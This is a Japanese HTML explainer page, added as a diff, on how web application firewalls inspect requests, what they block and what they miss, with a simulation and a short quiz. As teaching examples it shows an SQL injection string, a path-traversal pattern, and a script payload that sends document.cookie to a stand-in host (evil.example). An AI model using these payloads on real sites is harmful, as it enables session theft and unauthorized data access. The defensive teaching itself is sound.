@@ -1,0 +1,476 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WAF のしくみ：入口で何を見て、何を止められないか</title>
+<meta name="description" content="WAF（Web Application Firewall）が HTTP リクエストのどこを見て何を止めるのか、ファイアウォールやアプリ側の対策と何が違い、何は止められないのかを図とシミュレーションで説明する。">
+<meta name="memo:tags" content="セキュリティ, ネットワーク, インフラ">
+<meta name="memo:date" content="2026-12-05">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@500;700&family=Noto+Sans+JP:wght@400;500;700&display=swap">
+<style>
+:root {
+  --bg: #f6f7f9;
+  --surface: #ffffff;
+  --fg: #1c2230;
+  --fg-2: #5a6376;
+  --line: #dde1e8;
+  --accent: #0077b6; /* 実際の色は memo.config.json の branding で決まり、memo:head が上書きする */
+  --chip: #eceff4;
+}
+@media (prefers-color-scheme: dark) {
+  :root {
+    --bg: #0a0e14;
+    --surface: #111823;
+    --fg: #cdd9e5;
+    --fg-2: #7d8b9d;
+    --line: #1e2d3d;
+    --accent: #00d4ff;
+    --chip: #18222f;
+  }
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+  background: var(--bg);
+  color: var(--fg);
+  font-family: 'Noto Sans JP', system-ui, sans-serif;
+  font-size: 15px;
+  line-height: 1.7;
+  padding: 40px 16px 72px;
+}
+.wrap { max-width: 880px; margin: 0 auto; }
+h1 {
+  font-family: 'JetBrains Mono', ui-monospace, monospace;
+  font-size: clamp(1.2rem, 4vw, 1.6rem);
+  color: var(--accent);
+  letter-spacing: 0.06em;
+}
+.subtitle { color: var(--fg-2); font-size: 0.85rem; margin: 4px 0 28px; }
+h2 {
+  font-size: 1.1rem;
+  margin: 36px 0 12px;
+  padding-left: 10px;
+  border-left: 3px solid var(--accent);
+}
+h3 { font-size: 0.95rem; margin: 18px 0 6px; }
+p { margin: 8px 0; }
+ul.plain { margin: 6px 0 6px 1.2em; }
+a { color: var(--accent); }
+code {
+  font-family: 'JetBrains Mono', ui-monospace, monospace;
+  font-size: max(0.85em, 0.68rem);
+  background: var(--chip);
+  padding: 1px 5px;
+  border-radius: 4px;
+  overflow-wrap: anywhere;
+}
+pre {
+  font-family: 'JetBrains Mono', ui-monospace, monospace;
+  font-size: 0.8rem;
+  background: var(--surface);
+  border: 1px solid var(--line);
+  border-radius: 8px;
+  padding: 12px 14px;
+  overflow-x: auto;
+}
+.card {
+  background: var(--surface);
+  border: 1px solid var(--line);
+  border-radius: 10px;
+  padding: 16px 18px;
+}
+
+/* タブ */
+.tabs { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 12px; }
+.tab {
+  border: 1px solid var(--line);
+  background: var(--chip);
+  color: var(--fg-2);
+  border-radius: 999px;
+  padding: 5px 14px;
+  font: 600 0.78rem 'JetBrains Mono', ui-monospace, monospace;
+  cursor: pointer;
+}
+.tab[aria-selected="true"] { background: var(--accent); border-color: var(--accent); color: var(--bg); }
+.panel[hidden] { display: none; }
+
+/* 入口の図 */
+.flow {
+  display: flex;
+  align-items: stretch;
+  gap: 6px;
+  margin: 12px 0 4px;
+}
+.flow .box {
+  flex: 1;
+  background: var(--surface);
+  border: 1px solid var(--line);
+  border-radius: 10px;
+  padding: 10px 10px;
+  text-align: center;
+  font-size: 0.8rem;
+}
+.flow .box b { display: block; font-family: 'JetBrains Mono', ui-monospace, monospace; font-size: 0.85rem; }
+.flow .box span { color: var(--fg-2); font-size: 0.74rem; display: block; line-height: 1.5; }
+.flow .box.is-waf { border: 2px solid var(--c-hl); }
+.flow .arrow { align-self: center; color: var(--fg-2); font-size: 0.9rem; }
+.flow .arrow::before { content: '→'; }
+@media (max-width: 600px) {
+  .flow { flex-direction: column; }
+  .flow .arrow { align-self: center; }
+  .flow .arrow::before { content: '↓'; }
+}
+
+/* 見る場所（リクエストの分解） */
+.req {
+  font-family: 'JetBrains Mono', ui-monospace, monospace;
+  font-size: 0.78rem;
+  background: var(--surface);
+  border: 1px solid var(--line);
+  border-radius: 10px;
+  padding: 4px 0;
+  overflow-x: auto;
+}
+.req .row { display: flex; gap: 10px; padding: 6px 14px; border-bottom: 1px dashed var(--line); }
+.req .row:last-child { border-bottom: 0; }
+.req .lbl { flex: 0 0 7.5em; color: var(--fg-2); font-family: 'Noto Sans JP', system-ui, sans-serif; font-size: 0.74rem; }
+.req .val { white-space: pre-wrap; overflow-wrap: anywhere; }
+.req mark { background: color-mix(in srgb, var(--c-ng) 18%, transparent); color: inherit; border-bottom: 2px solid var(--c-ng); padding: 0 2px; }
+
+/* シミュレーション */
+.sim-btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 12px; }
+.sim-btn {
+  border: 1px solid var(--line);
+  background: var(--chip);
+  color: var(--fg);
+  border-radius: 8px;
+  padding: 6px 10px;
+  font: 500 0.78rem 'Noto Sans JP', system-ui, sans-serif;
+  cursor: pointer;
+  text-align: left;
+}
+.sim-btn:hover { border-color: var(--accent); }
+.sim-btn[aria-pressed="true"] { background: var(--accent); border-color: var(--accent); color: var(--bg); }
+.sim-btn:focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
+.sim-panel[hidden] { display: none; }
+.sim-panel pre { margin: 6px 0 10px; }
+.verdict {
+  display: inline-block;
+  font: 700 0.78rem 'JetBrains Mono', ui-monospace, monospace;
+  padding: 2px 10px;
+  border-radius: 999px;
+  border: 1.5px solid currentColor;
+  margin-bottom: 6px;
+}
+.verdict.is-ok { color: var(--c-ok); }
+.verdict.is-ng { color: var(--c-ng); }
+.verdict.is-warn { color: var(--c-warn); }
+.sim-panel dl { display: grid; grid-template-columns: 6.5em 1fr; gap: 4px 10px; font-size: 0.86rem; }
+.sim-panel dt { color: var(--fg-2); font-size: 0.8rem; }
+@media (max-width: 480px) {
+  .sim-panel dl { grid-template-columns: 1fr; }
+  .sim-panel dt { margin-top: 6px; }
+}
+
+/* 比較表 */
+table { border-collapse: collapse; width: 100%; min-width: 560px; font-size: 0.84rem; }
+th, td { border-bottom: 1px solid var(--line); padding: 8px 10px; text-align: left; vertical-align: top; }
+th { font-size: 0.78rem; color: var(--fg-2); font-weight: 700; }
+td:first-child { white-space: nowrap; font-weight: 700; }
+
+/* 得意・苦手 */
+.split { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+.split .card h3 { margin-top: 0; }
+.split .card.is-ok h3::before { content: '○ '; color: var(--c-ok); }
+.split .card.is-ng h3::before { content: '✕ '; color: var(--c-ng); }
+@media (max-width: 600px) { .split { grid-template-columns: 1fr; } }
+
+footer#memo-backlink {
+  margin-top: 40px;
+  padding-top: 16px;
+  border-top: 1px solid var(--line);
+  text-align: center;
+}
+footer#memo-backlink a {
+  display: inline-block;
+  padding: 6px 14px;
+  border-radius: 999px;
+  background: var(--chip);
+  color: var(--fg-2);
+  font: 600 12px/1.4 'JetBrains Mono', ui-monospace, monospace;
+  letter-spacing: .08em;
+  text-decoration: none;
+}
+footer#memo-backlink a:hover { color: var(--accent); }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>WAF のしくみ</h1>
+  <p class="subtitle">Web Application Firewall は入口で何を見て、何を止めて、何は止められないのか</p>
+
+  <div class="card summary">
+    <strong>ざっくり言うと</strong>
+    <ul>
+      <li>WAF は、Web アプリの手前に立って HTTP リクエストの中身を検査する「入口の手荷物検査」。</li>
+      <li>URL・ヘッダー・本文を攻撃のパターンや回数のルールと照らし合わせ、怪しいものを通す前に止める。</li>
+      <li>アプリの穴をふさぐ道具ではなく時間を稼ぐ外側の層。権限の抜けなど、見た目が普通の攻撃は通る。</li>
+    </ul>
+  </div>
+
+  <h2 id="analogy">たとえると：ビルの入口の手荷物検査</h2>
+  <p>会社のビルを思い浮かべると、守りは何段にも分かれています。</p>
+  <div class="table-wrap card">
+    <table>
+      <thead><tr><th>ビルでいうと</th><th>Web でいうと</th><th>見ているもの</th></tr></thead>
+      <tbody>
+        <tr><td>門と守衛</td><td>ファイアウォール</td><td>どこから来て、どの入口（ポート）を使うか。荷物の中は見ない</td></tr>
+        <tr><td>手荷物検査</td><td>WAF</td><td>持ち込む荷物（リクエストの中身）に危ない物が入っていないか</td></tr>
+        <tr><td>各部屋の鍵・受付</td><td>アプリの認証・認可</td><td>この人がこの部屋（データ）に入ってよいか</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>手荷物検査は「刃物っぽい形の物」は見つけられますが、「社員証を持った人が、自分の部署ではない部屋に入る」ことは止められません。WAF も同じで、<b>中身の形が怪しいリクエスト</b>は得意、<b>形は普通だが、やってはいけない操作</b>は苦手です。</p>
+
+  <h2 id="where">どこに立っているか</h2>
+  <div class="flow" role="img" aria-label="利用者から、WAF、ロードバランサ、アプリ、データベースの順にリクエストが流れる">
+    <div class="box"><b>利用者</b><span>ブラウザ・アプリ・攻撃者も同じ道を通る</span></div>
+    <div class="arrow" aria-hidden="true"></div>
+    <div class="box is-waf"><b>WAF</b><span>TLS を解いて中身を検査。怪しければここで 403</span></div>
+    <div class="arrow" aria-hidden="true"></div>
+    <div class="box"><b>LB / プロキシ</b><span>振り分け</span></div>
+    <div class="arrow" aria-hidden="true"></div>
+    <div class="box"><b>アプリ</b><span>認証・認可・入力の扱い</span></div>
+    <div class="arrow" aria-hidden="true"></div>
+    <div class="box"><b>DB</b><span>データ</span></div>
+  </div>
+  <div class="legend"><span><i style="background:var(--c-hl)"></i>このメモの主役（WAF）</span></div>
+  <p>WAF は独立した箱とは限りません。置き方はおもに 3 通りです。</p>
+  <ul class="plain">
+    <li><b>CDN・クラウドの機能として</b>: Cloudflare、AWS WAF（CloudFront・ALB に付ける）など。オリジンに届く前に落とせるので、いまはこれが多い</li>
+    <li><b>リバースプロキシのモジュールとして</b>: nginx・Apache に ModSecurity を、Caddy・Envoy に Coraza を組み込む</li>
+    <li><b>アプリの中のライブラリとして</b>: アプリの処理の直前で検査する</li>
+  </ul>
+  <p>どの置き方でも共通するのは、<b>HTTPS の中身を読むには、WAF の位置で TLS を解く（終端する）必要がある</b>ことです。暗号化されたまま素通しする構成では、WAF は中身を見られません。</p>
+
+  <h2 id="what">リクエストのどこを見ているか</h2>
+  <p>WAF は HTTP リクエストを部品に分け、それぞれをルールと照らし合わせます。下は SQL インジェクションを狙ったリクエストの例で、印の付いた部分がルールに引っかかります。</p>
+  <div class="req" role="group" aria-label="HTTP リクエストを部品に分けた例">
+    <div class="row"><span class="lbl">メソッド・パス</span><span class="val">GET /products</span></div>
+    <div class="row"><span class="lbl">クエリ</span><span class="val">?id=<mark>1' OR '1'='1</mark></span></div>
+    <div class="row"><span class="lbl">ヘッダー</span><span class="val">User-Agent: sqlmap/1.8　Cookie: session=…</span></div>
+    <div class="row"><span class="lbl">本文</span><span class="val">（GET なので空。POST ならフォームや JSON の中身も見る）</span></div>
+    <div class="row"><span class="lbl">送信元・回数</span><span class="val">203.0.113.7 から 1 分間に 600 回</span></div>
+  </div>
+  <div class="legend"><span><i style="background:var(--c-ng)"></i>攻撃のパターンに一致した部分</span></div>
+  <p class="note">ヘッダーの <code>sqlmap</code> は攻撃ツールの名前で、これも判定材料になります。ただし User-Agent は自由に書き換えられるので、決め手にはなりません。</p>
+
+  <h3 id="rules">照らし合わせるルールの種類</h3>
+  <div class="tabs" role="tablist">
+    <button class="tab" role="tab" aria-selected="true" data-panel="r1">シグネチャ</button>
+    <button class="tab" role="tab" aria-selected="false" data-panel="r2">回数・レート</button>
+    <button class="tab" role="tab" aria-selected="false" data-panel="r3">送信元・ボット</button>
+    <button class="tab" role="tab" aria-selected="false" data-panel="r4">自分で書くルール</button>
+  </div>
+  <div class="panel card" id="r1">
+    <p><b>既知の攻撃の「形」に一致するか</b>を見る、WAF の中心の機能です。<code>' OR '1'='1</code>（SQL インジェクション）、<code>&lt;script&gt;</code>（XSS）、<code>../../etc/passwd</code>（パストラバーサル）のような典型的な文字の並びを探します。</p>
+    <p>ルール集は自分で書かず、ベンダーが用意して更新する<b>マネージドルール</b>や、オープンソースの <b>OWASP Core Rule Set (CRS)</b> を使うのが普通です。新しい脆弱性が公表されると、ルールが追加されてアプリを直すまでの盾になります（仮想パッチ）。</p>
+  </div>
+  <div class="panel card" id="r2" hidden>
+    <p><b>同じ送信元から短時間に何回来たか</b>を数えます。ログイン画面への総当たり、在庫の買い占め、API の叩きすぎなどを、中身が普通でも回数で止めます。</p>
+    <p>どこまでを「1 人」と数えるか（IP・セッション・API キー）が設計の要です。詳しくは <a href="rate-limiting.html">レート制限</a> のメモへ。</p>
+  </div>
+  <div class="panel card" id="r3" hidden>
+    <p><b>どこから・何が来ているか</b>を見ます。悪評のある IP の一覧、国や地域、ブラウザらしい振る舞いをするか（JavaScript を実行できるか、など）でボットを見分け、ブロックや確認画面（チャレンジ）を出します。</p>
+  </div>
+  <div class="panel card" id="r4" hidden>
+    <p><b>自分のアプリの事情に合わせたルール</b>です。「<code>/admin</code> は社内の IP からだけ」「この API は POST 以外を拒否」「この JSON の項目は数字だけ」など、アプリを知っている人にしか書けない条件を足します。</p>
+    <p>許可するものだけを列挙して残りを全部拒否する書き方（ポジティブセキュリティモデル、ホワイトリスト方式）は強力ですが、アプリが変わるたびにルールも直す必要があります。</p>
+  </div>
+
+  <h3 id="actions">一致したら何をするか</h3>
+  <ol class="steps">
+    <li><b>ブロック</b>リクエストを後ろに渡さず、WAF が 403 などを返す。アプリには届かない</li>
+    <li><b>チャレンジ</b>確認画面を挟み、人間のブラウザなら通す。ボット対策で使う</li>
+    <li><b>検知だけ（ログ・カウント）</b>通しつつ記録する。新しいルールを入れるときは、まずこれで誤検知がないかを見てからブロックに切り替える</li>
+  </ol>
+  <p>CRS のように、1 つのルールで即ブロックせず、引っかかったルールの点数を足して<b>合計がしきい値を超えたら止める</b>（アノマリースコア）方式もあります。しきい値を下げるほど厳しく、誤検知も増えます。</p>
+
+  <h2 id="sim">試してみる：このリクエストは通る？</h2>
+  <p>リクエストを選ぶと、WAF がどう判断するか、そしてそれで本当に安全かを表示します。判定の色は WAF の動作を表し、安全かどうかは「結果」の欄で説明します。</p>
+  <div class="legend"><span><i style="background:var(--c-ok)"></i>通過</span><span><i style="background:var(--c-warn)"></i>回数で制限</span><span><i style="background:var(--c-ng)"></i>ブロック</span></div>
+  <div class="sim-btns" role="group" aria-label="リクエストを選ぶ">
+    <button class="sim-btn" aria-pressed="true" data-sim="s1">普通の検索</button>
+    <button class="sim-btn" aria-pressed="false" data-sim="s2">SQL インジェクション</button>
+    <button class="sim-btn" aria-pressed="false" data-sim="s3">コメント欄に script</button>
+    <button class="sim-btn" aria-pressed="false" data-sim="s4">ログインの総当たり</button>
+    <button class="sim-btn" aria-pressed="false" data-sim="s5">他人の注文を見る</button>
+    <button class="sim-btn" aria-pressed="false" data-sim="s6">SQL の解説記事を投稿</button>
+  </div>
+
+  <div class="sim-panel card" id="s1">
+    <pre>GET /search?q=赤い靴</pre>
+    <span class="verdict is-ok">通過</span>
+    <dl>
+      <dt>WAF の判断</dt><dd>どのルールにも一致しないので、そのままアプリへ渡す。</dd>
+      <dt>結果</dt><dd>正しい。普通の利用者の邪魔をしないのも WAF の大事な仕事。</dd>
+    </dl>
+  </div>
+  <div class="sim-panel card" id="s2" hidden>
+    <pre>GET /products?id=1' OR '1'='1</pre>
+    <span class="verdict is-ng">ブロック（403）</span>
+    <dl>
+      <dt>WAF の判断</dt><dd>クエリが SQL インジェクションのシグネチャに一致。アプリに届く前に止める。</dd>
+      <dt>結果</dt><dd>WAF の得意分野。ただし書き方を少し変えた（エンコードした・別の構文にした）攻撃はすり抜けることがあるので、アプリ側のプレースホルダ（プリペアドステートメント）が本当の対策。</dd>
+    </dl>
+  </div>
+  <div class="sim-panel card" id="s3" hidden>
+    <pre>POST /comments
+body: text=&lt;script&gt;fetch('//evil.example/?c='+document.cookie)&lt;/script&gt;</pre>
+    <span class="verdict is-ng">ブロック（403）</span>
+    <dl>
+      <dt>WAF の判断</dt><dd>本文が XSS のシグネチャに一致。</dd>
+      <dt>結果</dt><dd>典型的な形なので止まる。表示するときのエスケープと、セキュリティヘッダー（CSP）が本当の対策なのは同じ。</dd>
+    </dl>
+  </div>
+  <div class="sim-panel card" id="s4" hidden>
+    <pre>POST /login  （同じ IP から 1 分間に 300 回、パスワードだけ変えて）</pre>
+    <span class="verdict is-warn">途中から制限（429・403 やチャレンジ）</span>
+    <dl>
+      <dt>WAF の判断</dt><dd>1 回ずつの中身は普通なのでシグネチャには一致しない。レートのルールが回数を数えて、しきい値を超えたら止める。</dd>
+      <dt>結果</dt><dd>レートのルールを設定していなければ全部通る。IP を大量に変えてくる攻撃には弱いので、アカウント単位のロックや多要素認証と組み合わせる。</dd>
+    </dl>
+  </div>
+  <div class="sim-panel card" id="s5" hidden>
+    <pre>GET /api/orders/1002
+Cookie: session=（ログイン済みの本人のもの。注文 1002 は他人の注文）</pre>
+    <span class="verdict is-ok">通過</span>
+    <dl>
+      <dt>WAF の判断</dt><dd>形は完全に普通のリクエスト。怪しい文字もなく、回数も少ない。</dd>
+      <dt>結果</dt><dd><b>危険なのに通る。</b>「この人がこの注文を見てよいか」はアプリにしか判断できない（認可の抜け・IDOR）。WAF では守れない代表例。</dd>
+    </dl>
+  </div>
+  <div class="sim-panel card" id="s6" hidden>
+    <pre>POST /articles
+body: 「SELECT * FROM users WHERE id = 1 OR 1=1 は危険な例です」</pre>
+    <span class="verdict is-ng">ブロック（403）</span>
+    <dl>
+      <dt>WAF の判断</dt><dd>本文が SQL インジェクションのシグネチャに一致。</dd>
+      <dt>結果</dt><dd><b>正しい利用者なのに止まる（誤検知）。</b>WAF は意図を知らず形だけを見るので起きる。対処は、このパスや項目だけルールを除外する、検知だけモードで様子を見る、など。</dd>
+    </dl>
+  </div>
+
+  <h2 id="limits">得意なこと・苦手なこと</h2>
+  <div class="split">
+    <div class="card is-ok">
+      <h3>得意</h3>
+      <ul class="plain">
+        <li>典型的な攻撃の形（SQL インジェクション・XSS など）を入口で落とす</li>
+        <li>回数の多すぎるアクセス・ボットを止める</li>
+        <li>脆弱性が公表されてからアプリを直すまでの時間を稼ぐ（仮想パッチ）</li>
+        <li>攻撃の傾向をログで見られるようにする</li>
+      </ul>
+    </div>
+    <div class="card is-ng">
+      <h3>苦手</h3>
+      <ul class="plain">
+        <li>認可の抜け（他人のデータを見る）など、形が普通の攻撃</li>
+        <li>業務ロジックの穴（クーポンの重複適用、マイナスの数量など）</li>
+        <li>エンコードや書き方を変えた、ルールにない攻撃</li>
+        <li>TLS を解かない構成での中身の検査</li>
+      </ul>
+    </div>
+  </div>
+  <p>WAF は <a href="layered-defense.html">多層防御</a> のいちばん外側の層です。外側で大半を落とし、すり抜けたものはアプリの対策（入力の扱い・認証・認可）で止める、という分担になります。</p>
+
+  <h2 id="myths">よくある誤解</h2>
+  <details class="myth"><summary>WAF を入れたから、アプリの脆弱性対策はしなくてよい</summary><p>WAF は既知の形しか止められず、書き方を変えた攻撃や形が普通の攻撃は通ります。プレースホルダやエスケープ、サーバー側での認可の確認といったアプリの対策が本体で、WAF はその外側で時間を稼ぐ層です。</p></details>
+  <details class="myth"><summary>ファイアウォールがあれば WAF はいらない</summary><p>ファイアウォールは送信元とポートを見るので、443 番ポートへの HTTPS は正規の通信として通します。Web への攻撃はその 443 番の中身に入っているので、中身を見る WAF とは守る場所が違います。</p></details>
+  <details class="myth"><summary>マネージドルールを有効にすれば、あとは放っておいてよい</summary><p>自分のアプリの正しいリクエストが誤検知で止まることがあり、ログを見て除外ルールを足す運用が要ります。新しいルールは検知だけのモードで様子を見てからブロックにするのが安全です。</p></details>
+
+  <h2 id="related">関連メモ</h2>
+  <ul class="related">
+    <li><a href="layered-defense.html">層を重ねて守る</a> — WAF が受け持つ「境界」の層と、その内側の層の分担</li>
+    <li><a href="web-vulnerabilities.html">実装起因の脆弱性（入力の扱い）</a> — WAF が形で止める攻撃の、アプリ側の本当の対策</li>
+    <li><a href="request-vulnerabilities.html">実装起因の脆弱性（リクエストと権限）</a> — WAF では止められない認可の抜けの例</li>
+    <li><a href="rate-limiting.html">レート制限のアルゴリズム</a> — WAF の回数のルールの数え方と置き場所</li>
+    <li><a href="lb-proxy-cdn.html">ロードバランサ・リバースプロキシ・CDN</a> — WAF が同居する中継役と、TLS を解く場所</li>
+  </ul>
+
+  <h2 id="sources">参考</h2>
+  <ul class="sources">
+    <li><a href="https://owasp.org/www-community/Web_Application_Firewall">OWASP: Web Application Firewall</a></li>
+    <li><a href="https://coreruleset.org/docs/">OWASP Core Rule Set ドキュメント</a>（アノマリースコア）</li>
+    <li><a href="https://docs.aws.amazon.com/waf/latest/developerguide/waf-chapter.html">AWS WAF 開発者ガイド</a>（Block・Count・CAPTCHA などのアクション）</li>
+    <li><a href="https://developers.cloudflare.com/waf/">Cloudflare WAF ドキュメント</a></li>
+  </ul>
+
+  <footer id="memo-backlink"><a href="index.html">&larr; 一覧に戻る</a></footer>
+</div>
+
+<script>
+document.querySelectorAll('.tabs').forEach(group => {
+  group.addEventListener('click', e => {
+    const tab = e.target.closest('.tab');
+    if (!tab) return;
+    group.querySelectorAll('.tab').forEach(t => {
+      const on = t === tab;
+      t.setAttribute('aria-selected', String(on));
+      document.getElementById(t.dataset.panel).hidden = !on;
+    });
+  });
+});
+document.querySelectorAll('.sim-btns').forEach(group => {
+  group.addEventListener('click', e => {
+    const btn = e.target.closest('.sim-btn');
+    if (!btn) return;
+    group.querySelectorAll('.sim-btn').forEach(b => {
+      const on = b === btn;
+      b.setAttribute('aria-pressed', String(on));
+      document.getElementById(b.dataset.sim).hidden = !on;
+    });
+  });
+});
+</script>
+
+<script type="application/json" id="memo-quiz">
+[
+  {
+    "q": "ファイアウォールで 443 番ポート以外を閉じている Web サーバーに、フォーム経由で SQL インジェクションが届いた。なぜファイアウォールで止まらなかった？",
+    "choices": ["ファイアウォールは送信元とポートを見るだけで、HTTPS の中身の文字列は見ないから", "攻撃者が 443 番以外の開いていないポートを経由して、こっそり侵入したから", "SQL インジェクションは HTTP ではなく DB への直接接続で行われる攻撃だから"],
+    "answer": 0,
+    "explain": "攻撃は正規の 443 番の通信の中身に入っている。中身を検査するのは WAF の役目。",
+    "ref": "#analogy"
+  },
+  {
+    "q": "ログイン済みの利用者が URL の注文番号を書き換えて、他人の注文を見られてしまった。WAF のマネージドルールを有効にすれば防げる？",
+    "choices": ["防げる。URL の数字の書き換えは、シグネチャが攻撃のパターンとして検知する", "防げない。リクエストの形は普通なので、見てよいかの判断はアプリの認可で行う必要がある", "防げる。WAF がセッションの中身と注文の持ち主を照らし合わせて確かめる"],
+    "answer": 1,
+    "explain": "怪しい文字も回数の多さもないので WAF は通す。誰のデータかを知っているのはアプリだけ。",
+    "ref": "#sim"
+  },
+  {
+    "q": "WAF に新しいマネージドルールを追加したい。本番の利用者を巻き込まないために最初にやることは？",
+    "choices": ["すぐにブロックで有効にし、利用者から苦情が来たらそのルールだけ外す", "アノマリースコアのしきい値を最も低くして、少しでも怪しければ止める", "検知だけ（ログ・カウント）のモードで入れ、誤検知がないかを確かめてからブロックにする"],
+    "answer": 2,
+    "explain": "正しいリクエストが止まる誤検知は避けられないので、まず通しながら記録して影響を見る。",
+    "ref": "#actions"
+  },
+  {
+    "q": "WAF の手前で TLS を終端せず、暗号化された通信をそのままアプリのサーバーまで素通しする（TLS パススルー）構成にしている。WAF はどうなる？",
+    "choices": ["暗号化されたまま通るので、WAF はリクエストの中身を検査できない", "WAF が鍵なしでも自動で復号するので、問題なく検査できる", "TLS を解かないほうが WAF の検査が速く正確になる"],
+    "answer": 0,
+    "explain": "中身を読むには WAF の位置で TLS を終端する必要がある。",
+    "ref": "#where"
+  },
+  {
+    "q": "技術ブログで SQL の書き方を説明する記事を投稿すると、毎回 403 になる。いちばん適切な対処は？",
+    "choices": ["WAF を丸ごと無効にする", "記事の投稿のパスや項目に限って、該当ルールを除外する", "記事の本文を Base64 にしてから送るよう利用者に頼む"],
+    "answer": 1,
+    "explain": "WAF は意図を知らず形だけで判断するので誤検知が起きる。範囲を絞って除外し、他の場所の守りは残す。",
+    "ref": "#sim"
+  }
+]
+</script>
+</body>
+</html>
